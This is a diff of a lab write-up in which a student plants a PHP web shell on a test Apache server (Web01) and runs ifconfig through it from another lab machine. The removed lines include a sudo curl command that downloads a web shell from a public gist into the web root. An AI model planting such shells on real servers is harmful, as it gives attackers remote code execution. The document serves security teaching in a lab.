@@ -48,20 +48,15 @@ On RW01, use the ```curl``` command to access Web01 by its IP address.
 
 ![image](https://github.com/user-attachments/assets/4f74ec5e-dd9b-4b19-b8c2-84c8ad17a575)
 
-On Web01, download and save the following PHP web shell from https://gist.githubusercontent.com/joswr1ght/22f40787de19d80d110b37fb79ac3985/raw/c871f130a12e97090a08d0ab855c1b7a93ef1150/easy-simple-php-webshell.php to a .php file on Web01.
+On Web01, I created the following .php file in the **/var/www/html** directory.
 
-```
-sudo curl -so - "https://gist.githubusercontent.com/joswr1ght/22f40787de19d80d110b37fb79ac3985/raw/c871f130a12e97090a08d0ab855c1b7a93ef1150/easy-simple-php-webshell.php" > shell.php
-```
+![image](https://github.com/user-attachments/assets/68d96b75-7171-4b68-87b5-8f58692e83a3)
 
-Move the file to the **/var/www/html** directory and verify that the contents have been saved to the file.
+Then I changed the extension of the **index.html** file to **index.htm**, removed the **/etc/httpd/conf.d/welcome.conf** file of the default Apache webpage, and restarted Apache.
 
-```sudo mv shell.php /var/www/html```
+On RW01, I ran the command ```/sbin/ifconfig``` on the **shell.php** file to execute remote code.
 
-![image](https://github.com/user-attachments/assets/0bb8bfb8-58ff-4de7-b277-a12bf17370aa)
-
-[Resume on deliverable 3]
-
+![image](https://github.com/user-attachments/assets/7f08da07-d4df-44de-9ad6-775d935adbb2)
 ***
 # Troubleshooting
 ## Unable to install **curl** on RW01
